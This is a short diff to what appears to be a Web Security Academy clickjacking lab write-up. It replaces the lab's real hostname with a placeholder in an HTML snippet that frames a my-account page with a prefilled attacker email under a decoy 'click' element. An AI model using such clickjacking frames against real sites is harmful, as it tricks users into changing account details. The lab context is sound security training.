@@ -90,7 +90,7 @@
         </style>
         <div>click</div>
         <iframe sandbox="allow-forms"
-        src="https://0a6e002403dce8a5806358e6004f00a1.web-security-academy.net/my-account?email=hacker@attacker-website.com"></iframe>
+        src="https://uuid.web-security-academy.net/my-account?email=hacker@attacker-website.com"></iframe>
         ```
 
 </details>
